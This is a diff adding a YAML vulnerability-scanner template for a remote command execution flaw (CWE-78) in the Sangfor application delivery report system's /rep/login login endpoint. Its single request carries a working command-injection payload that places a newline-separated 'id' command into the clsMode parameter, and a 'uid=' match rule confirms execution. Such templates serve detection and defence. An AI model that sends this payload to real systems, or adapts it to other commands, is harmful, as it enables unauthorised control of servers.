@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3181
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /rep/login
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: clsMode=cls_mode_login%0Aid%0A&index=index&log_type=report&loginType=account&page=login&rnd=0&userID=admin&userPsw=123
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: uid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服应用交付管理系统rep/login远程命令执行漏洞
+    Description: |-
+      深信服应用交付管理系统login存在远程命令执行漏洞，攻击者通过漏洞可以获取服务器权限，执行任意命令。
+      按预期响应特征判定：响应包含特征串「uid=」即判定。 依据：原文给出完整数据包：rep/login 的 clsMode 参数换行命令注入（原文 %0Als%0A），响应页面回显命令输出；此处换为 %0Aid%0A，响应含 uid=（公知利用特征）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app.name="SANGFOR 深信服应用交付报表系统" - 登录页面
+  en:
+    Name: Sangfor Remote Command Execution (Echo)
+    Description: |-
+      Judged by expected response signature: "uid=".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Sangfor
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/nfnaaq9o1k6tgszw
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
